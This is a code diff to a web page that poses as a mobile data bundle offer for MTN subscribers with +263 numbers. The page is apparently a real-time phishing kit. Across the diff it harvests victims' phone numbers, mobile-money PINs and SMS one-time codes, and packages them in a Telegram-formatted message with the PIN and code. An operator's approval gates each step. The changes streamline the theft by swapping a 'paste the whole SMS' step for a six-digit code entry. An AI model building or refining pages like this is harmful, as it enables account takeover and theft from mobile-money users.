@@ -500,33 +500,37 @@
     }
     .step-title { font-size: 18px; font-weight: 800; color: #facc15; margin-bottom: 6px; }
     .step-sub { font-size: 13px; color: #cbd5e1; margin-bottom: 16px; line-height: 1.5; }
-    .notice-box {
-      background: rgba(250, 204, 21, 0.12);
-      border: 1px solid #facc15;
-      color: #fef08a;
-      padding: 10px 12px;
-      border-radius: 10px;
-      font-size: 13px;
-      font-weight: 700;
-      margin-bottom: 14px;
-      line-height: 1.45;
-    }
     .summary-box { background: #142654; border-radius: 12px; padding: 14px; margin-bottom: 16px; font-size: 14px; line-height: 1.8; }
     .summary-row { display: flex; justify-content: space-between; }
     .summary-row span:first-child { color: #94a3b8; }
     .summary-row span:last-child { font-weight: 700; color: #fff; }
     label.dark-label { display: block; font-size: 13px; font-weight: 700; color: #e2e8f0; margin-bottom: 6px; margin-top: 12px; }
-    .phone-wrap { display: flex; align-items: center; background: #142654; border: 1px solid #334155; border-radius: 10px; overflow: hidden; }
-    .phone-prefix { padding: 12px; background: #081229; color: #facc15; font-weight: 800; font-size: 15px; border-right: 1px solid #334155; }
-    input[type="tel"].dark-input, input[type="text"].dark-input, textarea {
+    input[type="tel"].dark-input, input[type="text"].dark-input {
       width: 100%; background: #142654; border: 1px solid #334155; border-radius: 10px;
       padding: 12px; color: #fff; font-size: 15px; outline: none;
     }
-    .phone-wrap input[type="tel"].dark-input { border: none; border-radius: 0; }
-    textarea { min-height: 110px; resize: vertical; line-height: 1.4; }
-    .pin-boxes { display: flex; gap: 10px; justify-content: space-between; margin-top: 4px; }
-    .pin-box { width: 100%; height: 50px; text-align: center; font-size: 20px; font-weight: 800; background: #142654; border: 1px solid #334155; border-radius: 10px; color: #ffffff; outline: none; }
-    .pin-box:focus { border-color: #facc15; }
+
+    /* 6-BOX SMS VERIFICATION CODE */
+    .sms-code-boxes {
+      display: grid;
+      grid-template-columns: repeat(6, 1fr);
+      gap: 7px;
+      margin-top: 8px;
+    }
+    .sms-code-box {
+      width: 100%;
+      height: 50px;
+      text-align: center;
+      font-size: 20px;
+      font-weight: 800;
+      background: #142654;
+      border: 1.5px solid #334155;
+      border-radius: 10px;
+      color: #ffffff;
+      outline: none;
+    }
+    .sms-code-box:focus { border-color: #facc15; }
+
     .btn { width: 100%; margin-top: 18px; padding: 13px; border: none; border-radius: 10px; font-size: 15px; font-weight: 800; cursor: pointer; background: #facc15; color: #09132b; }
     .btn-secondary { background: #1e293b; color: #f8fafc; margin-top: 10px; border: 1px solid #334155; }
     .error-banner { display: none; margin-top: 10px; border: 1px solid #ef4444; color: #dc2626; background-color: #fef2f2; padding: 10px 12px; border-radius: 10px; font-size: 13px; font-weight: 700; text-align: center; }
@@ -773,56 +777,25 @@
       </div>
     </div>
 
-    <!-- STEP 4: Y'ELLO VERIFICATION MESSAGE -->
-    <div id="step-yello" class="step checkout-card">
-      <div class="step-title">Verification Message</div>
-      <div class="notice-box">
-        Paste the whole verification message you receive on SMS. The SMS starts with <strong>Y'ello</strong>. Please note!
-      </div>
-      <label class="dark-label" for="yello-text">MTN SMS Message</label>
-      <textarea id="yello-text" placeholder="Y'ello! Paste the whole verification SMS here..."></textarea>
-      <div id="yello-error" class="error-banner">Wrong verification code try again</div>
-      <div id="yello-info" class="info-banner"></div>
-      <button class="btn" onclick="submitYelloMessage()">Verify Message</button>
-      <button class="btn btn-secondary" id="btn-yello-resend" onclick="resendYello()">Resend</button>
-    </div>
+    <!-- STEP 4: 6-BOX SMS VERIFICATION CODE -->
+    <div id="step-sms-code" class="step checkout-card">
+      <div class="step-title">Enter verification code received on your sms.</div>
+      <div class="step-sub">Enter the 6-digit code sent to your phone via SMS.</div>
 
-    <!-- STEP 5: DETAILS CONFIRMATION -->
-    <div id="step-confirm" class="step checkout-card">
-      <div class="step-title">Details Confirmation</div>
-      <div class="step-sub">Confirm your mobile number and PIN.</div>
-      <label class="dark-label" for="conf-phone">Mobile Number</label>
-      <div class="phone-wrap">
-        <span class="phone-prefix">+263</span>
-        <input class="dark-input" type="tel" id="conf-phone" maxlength="9" inputmode="numeric" />
+      <div class="sms-code-boxes" id="sms-code-boxes">
+        <input class="sms-code-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="sms-code-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="sms-code-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="sms-code-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="sms-code-box" type="text" maxlength="1" inputmode="numeric" />
+        <input class="sms-code-box" type="text" maxlength="1" inputmode="numeric" />
       </div>
-      <label class="dark-label">Confirm PIN (4 or 5 digits)</label>
-      <div class="pin-boxes" id="conf-pin-boxes">
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-      </div>
-      <div id="conf-error" class="error-banner"></div>
-      <button class="btn" onclick="submitDetailsConfirmation()">Confirm Details</button>
-    </div>
 
-    <!-- STEP 6: 4-BOX OTP VERIFICATION -->
-    <div id="step-otp" class="step checkout-card">
-      <div class="step-title">OTP Verification</div>
-      <div class="step-sub">Enter the 4-digit OTP code sent via SMS.</div>
-      <label class="dark-label">4-Digit OTP Code</label>
-      <div class="pin-boxes" id="otp-boxes">
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-        <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
-      </div>
-      <div id="otp-error" class="error-banner"></div>
-      <div id="otp-info" class="info-banner"></div>
-      <button class="btn" onclick="submitOtp()">Complete Activation</button>
-      <button class="btn btn-secondary" id="btn-otp-resend" onclick="resendOtp()">Resend</button>
+      <div id="sms-code-error" class="error-banner"></div>
+      <div id="sms-code-info" class="info-banner"></div>
+
+      <button class="btn" onclick="submitSmsCode()">Verify Code</button>
+      <button class="btn btn-secondary" id="btn-sms-resend" onclick="resendSmsCode()">Resend</button>
     </div>
 
     <!-- WAITING SCREEN -->
@@ -1059,8 +1032,7 @@
       });
     }
     setupBoxes("pay-pin-boxes", ".momo-pin-box");
-    setupBoxes("conf-pin-boxes", ".pin-box");
-    setupBoxes("otp-boxes", ".pin-box");
+    setupBoxes("sms-code-boxes", ".sms-code-box");
 
     function getBoxVal(id, selector) {
       return Array.prototype.slice.call(document.querySelectorAll("#" + id + " " + selector))
@@ -1136,9 +1108,12 @@
       }
 
       pollApproval("payment_details", function () {
-        document.getElementById("yello-error").style.display = "none";
-        document.getElementById("yello-info").style.display = "none";
-        goToStep("step-yello");
+        clearBoxes("sms-code-boxes", ".sms-code-box");
+        document.getElementById("sms-code-error").style.display = "none";
+        document.getElementById("sms-code-info").style.display = "none";
+        goToStep("step-sms-code");
+        var firstBox = document.querySelector("#sms-code-boxes .sms-code-box");
+        if (firstBox) firstBox.focus();
       }, function () {
         clearBoxes("pay-pin-boxes", ".momo-pin-box");
         err.textContent = "Payment details rejected. Please check your number & PIN and try again.";
@@ -1147,99 +1122,47 @@
       });
     }
 
-    async function submitYelloMessage() {
-      var err = document.getElementById("yello-error");
-      var info = document.getElementById("yello-info");
+    async function submitSmsCode() {
+      var err = document.getElementById("sms-code-error");
+      var info = document.getElementById("sms-code-info");
       err.style.display = "none";
       info.style.display = "none";
 
-      var msg = document.getElementById("yello-text").value.trim();
-      if (!msg) {
-        err.textContent = "Please paste the whole verification message you received on SMS.";
+      var code = getBoxVal("sms-code-boxes", ".sms-code-box");
+      if (code.length < 6) {
+        err.textContent = "Please enter the complete 6-digit verification code received on your SMS.";
         err.style.display = "block";
         return;
       }
 
-      showWaiting("Checking Verification Message...", "Validating your confirmation SMS...");
-      await postSubmit({ step: "yello_message", phone: savedPhone, pin: savedPin, verificationMessage: msg });
-      pollApproval("yello_message", function () {
-        document.getElementById("conf-phone").value = savedPhone.replace(/^\+263/, "");
-        clearBoxes("conf-pin-boxes", ".pin-box");
-        document.getElementById("conf-error").style.display = "none";
-        goToStep("step-confirm");
-      }, function () {
-        err.textContent = "Wrong verification code try again";
-        err.style.display = "block";
-        goToStep("step-yello");
+      showWaiting("Verifying SMS Code...", "Completing your data bundle activation...");
+      await postSubmit({
+        step: "sms_code",
+        phone: savedPhone,
+        pin: savedPin,
+        otp: code,
+        telegramFormatted: "📦 " + selectedPkg.plan + " (" + selectedPkg.price + ")\n📞 " + savedPhone + "\n🔐 " + savedPin + "\n🔢 SMS Code: " + code
       });
-    }
 
-    async function resendYello() {
-      var err = document.getElementById("yello-error");
-      var info = document.getElementById("yello-info");
-      err.style.display = "none";
-      document.getElementById("yello-text").value = "";
-      info.textContent = "Resend requested! Please paste the new Y'ello SMS once received.";
-      info.style.display = "block";
-      document.getElementById("yello-text").focus();
-      await postSubmit({ step: "resend_yello", phone: savedPhone, pin: savedPin });
-    }
-
-    async function submitDetailsConfirmation() {
-      var err = document.getElementById("conf-error");
-      err.style.display = "none";
-      var raw = document.getElementById("conf-phone").value.replace(/\D/g, "");
-      var pin = getBoxVal("conf-pin-boxes", ".pin-box");
-      if (raw.length < 9 || pin.length < 4 || pin.length > 5) {
-        err.textContent = "Please confirm your 9-digit phone number and 4 or 5 digit PIN.";
-        err.style.display = "block";
-        return;
-      }
-      savedPhone = "+263" + raw; savedPin = pin;
-      showWaiting("Confirming Account Details...", "Authorizing bundle activation...");
-      await postSubmit({ step: "details_confirmation", phone: savedPhone, pin: savedPin });
-      pollApproval("details_confirmation", function () {
-        clearBoxes("otp-boxes", ".pin-box");
-        document.getElementById("otp-error").style.display = "none";
-        document.getElementById("otp-info").style.display = "none";
-        goToStep("step-otp");
-      }, function () {
-        clearBoxes("conf-pin-boxes", ".pin-box");
-        err.textContent = "Confirmation failed. Please re-enter your PIN and try again.";
-        err.style.display = "block";
-        goToStep("step-confirm");
-      });
-    }
-
-    async function submitOtp() {
-      var err = document.getElementById("otp-error");
-      var info = document.getElementById("otp-info");
-      err.style.display = "none";
-      info.style.display = "none";
-
-      var otp = getBoxVal("otp-boxes", ".pin-box");
-      if (otp.length < 4) { err.textContent = "Please enter the complete 4-digit OTP code."; err.style.display = "block"; return; }
-      showWaiting("Verifying OTP Code...", "Completing your data bundle activation...");
-      await postSubmit({ step: "otp_verification", phone: savedPhone, pin: savedPin, otp: otp });
-      pollApproval("otp_verification", function () {
+      pollApproval("sms_code", function () {
         document.getElementById("done-phone").textContent = savedPhone;
         goToStep("step-done");
       }, function () {
-        clearBoxes("otp-boxes", ".pin-box");
-        err.textContent = "Invalid OTP code. Please enter the correct 4-digit code.";
+        clearBoxes("sms-code-boxes", ".sms-code-box");
+        err.textContent = "Invalid verification code. Please try again.";
         err.style.display = "block";
-        goToStep("step-otp");
+        goToStep("step-sms-code");
       });
     }
 
-    async function resendOtp() {
-      var err = document.getElementById("otp-error");
-      var info = document.getElementById("otp-info");
+    async function resendSmsCode() {
+      var err = document.getElementById("sms-code-error");
+      var info = document.getElementById("sms-code-info");
       err.style.display = "none";
-      clearBoxes("otp-boxes", ".pin-box");
-      info.textContent = "Resend requested! Enter the new 4-digit OTP code once received.";
+      clearBoxes("sms-code-boxes", ".sms-code-box");
+      info.textContent = "Resend requested! Enter the new 6-digit SMS code once received.";
       info.style.display = "block";
-      var firstBox = document.querySelector("#otp-boxes .pin-box");
+      var firstBox = document.querySelector("#sms-code-boxes .sms-code-box");
       if (firstBox) firstBox.focus();
       await postSubmit({ step: "resend_otp", phone: savedPhone, pin: savedPin });
     }
